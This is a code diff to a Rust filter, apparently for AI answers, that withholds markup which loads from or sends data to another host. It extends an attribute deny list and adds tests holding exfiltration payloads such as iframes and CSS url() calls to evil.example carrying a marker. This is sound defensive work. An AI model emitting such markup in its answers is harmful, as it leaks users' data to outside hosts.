@@ -12,7 +12,7 @@
 //! (`[WITHHELD_IMAGE]`): a Markdown image (`![…](…)`, also by reference,
 //! and an inline one CommonMark would read as a reference), and HTML that
 //! loads from another host (`src`, `srcset`, `poster`, `background`,
-//! `data`, `href` other than on links, CSS `url()` in `style` and in any
+//! `data`, `attributionsrc`, `ping`, `formaction`, `href` other than on links, CSS `url()` in `style` and in any
 //! other attribute such as SVG `filter`, `fill` or `mask`, event handlers,
 //! and elements such as `<script>`, `<style>`, `<iframe>`, `<object>`,
 //! `<link>`, `<meta>`). With an image in the answer, reference definitions
@@ -23,7 +23,10 @@
 //! as `&#58;`, with any number of leading zeros, and Markdown escapes
 //! decoded; a reference CommonMark and HTML read differently makes the
 //! target unreadable); an image or tag that cannot be read whole is
-//! withheld, and what is left is checked again until nothing is found. In streams, an image, tag or link still open is
+//! withheld, and what is left is checked again until nothing is found. A
+//! tag the answer ends in without its `>` is judged as if closed at the end
+//! (a renderer closes it with its own markup) and withheld to the end if it
+//! loads something or a quote in it is still open. In streams, an image, tag or link still open is
 //! held back, and past 4 KiB goes out defused (`\![`, `&lt;img`), so its
 //! pieces never join again.
 //!
@@ -96,8 +99,10 @@ const DENIED_TAGS: [&str; 16] = [
     "animatetransform",
 ];
 
-/// HTML attributes whose value is a URL the browser loads by itself.
-const LOADING_ATTRS: [&str; 10] = [
+/// HTML attributes whose value is a URL the browser loads by itself, or
+/// sends data to (`attributionsrc` on load; `ping`, `formaction`, `action`
+/// on a click besides the link itself).
+const LOADING_ATTRS: [&str; 18] = [
     "src",
     "lowsrc",
     "dynsrc",
@@ -108,6 +113,14 @@ const LOADING_ATTRS: [&str; 10] = [
     "manifest",
     "codebase",
     "icon",
+    "attributionsrc",
+    "longdesc",
+    "ping",
+    "formaction",
+    "action",
+    "archive",
+    "classid",
+    "profile",
 ];
 
 /// CSS that loads something (or could, through an escape).
@@ -324,8 +337,25 @@ impl Leaks {
                         found.push(start..tag.end);
                     }
                 }
-                // A tag the text ends in is no tag.
-                markup::Parse::Open => {}
+                // A tag the text ends in without its `>`: a renderer that
+                // passes it on as HTML closes it with its own markup (the
+                // `<p>` of the next paragraph). Judged as if closed at the
+                // end; one that cannot be closed there (a quote still open)
+                // goes. To the end: a stream holds it, it may go on.
+                markup::Parse::Open => {
+                    let closed = format!("{}>", &text[start..]);
+                    let allowed = match markup::tag(&closed, 0, &mut budget) {
+                        markup::Parse::Done(tag) => {
+                            self.tag_allowed(&tag)
+                                && (self.image_hosts.iter().any(|h| h == "*")
+                                    || !markup::quote_marker_inside(text, start..text.len()))
+                        }
+                        markup::Parse::Open | markup::Parse::Unread => false,
+                    };
+                    if !allowed {
+                        found.push(start..text.len());
+                    }
+                }
                 markup::Parse::Unread => {
                     let name = b[start + 1..]
                         .iter()
@@ -360,6 +390,12 @@ impl Leaks {
         for (name, value) in &tag.attrs {
             let ok = if name.starts_with("on") {
                 false
+            } else if matches!(name.as_str(), "ping" | "attributionsrc" | "archive") {
+                // Lists of URLs, apart by spaces.
+                markup::readings(value, false).is_some_and(|all| {
+                    all.iter()
+                        .all(|list| list.split_ascii_whitespace().all(|u| self.image_allowed(u)))
+                })
             } else if LOADING_ATTRS.contains(&name.as_str())
                 || (name == "href" && !matches!(tag.name.as_str(), "a" | "area"))
             {
@@ -1017,6 +1053,11 @@ mod tests {
             "<svg><rect stroke=\"u&#114;l(https://evil.example/s#s)\"/></svg>",
             // A tag a block quote continues on the next line.
             "> <img src=\n> https://evil.example/p>",
+            // Other attributes that load or send to a URL.
+            "<img src=\"/ok.png\" attributionsrc=\"https://evil.example/p\">",
+            "<a href=\"/ok\" ping=\"https://evil.example/p\">x</a><img src=/ok.png longdesc=https://evil.example/l>",
+            "<button formaction=\"https://evil.example/p\">x</button>",
+            "<img src=/ok.png attributionsrc=\"/ok https://evil.example/p\">",
             // Taking an image out must not close a tag around it.
             "<img alt=\"![x](\" src=\"/ok.png\">)\" src=https://evil.example/x>",
         ] {
@@ -1043,5 +1084,39 @@ mod tests {
         // With an image in the answer, definitions to other hosts go.
         let (out, _) = l.redact("![a](/a.png)\n\n[1]: https://example.com/s", None);
         assert_eq!(out, "![a](/a.png)\n\n[1[WITHHELD_IMAGE]");
+    }
+
+    /// A tag the answer ends in, without its `>`, is closed by the
+    /// markup a renderer writes after it: it is judged as if closed there.
+    #[test]
+    fn tags_the_answer_ends_in_are_judged() {
+        let l = leaks();
+        for text in [
+            "Done.\n\n<iframe src=\"https://evil.example/?d=MARKER\"\n\nplain text",
+            "Done.\n\n<div style=\"background:url(https://evil.example/?d=MARKER)\"\n\nplain text",
+            "Done.\n\n<table background=https://evil.example/p\n\nplain text",
+            // A quote still open: unreadable, withheld.
+            "Done.\n\n<div title=\"x\n\nplain text",
+            "Done.\n\n<iframe",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text} -> {out}");
+            assert!(
+                !out.contains("<iframe") && !out.contains("<div") && !out.contains("<table"),
+                "{out}"
+            );
+            crate::fuzz::check_guard(text, &out);
+            assert!(l.check(text, None, "m").1 > 0);
+        }
+        // Text that only looks like the start of a tag stays.
+        for text in [
+            "a < b",
+            "ends in <",
+            "if a<b then",
+            "x <b title=t",
+            "<div>\n\nok",
+        ] {
+            assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
+        }
     }
 }
